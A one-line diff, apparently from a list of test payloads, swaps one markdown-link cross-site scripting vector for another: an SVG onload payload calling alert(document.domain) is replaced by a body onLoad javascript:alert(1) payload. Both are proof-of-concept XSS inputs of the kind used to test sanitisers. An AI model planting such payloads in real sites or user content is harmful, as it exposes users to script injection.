@@ -1,1 +1,1 @@
-[XSS]("><svg/onload=alert(document.domain)>)
+[XSS](<body onLoad body onLoad="javascript:javascript:alert(1)"></body onLoad)
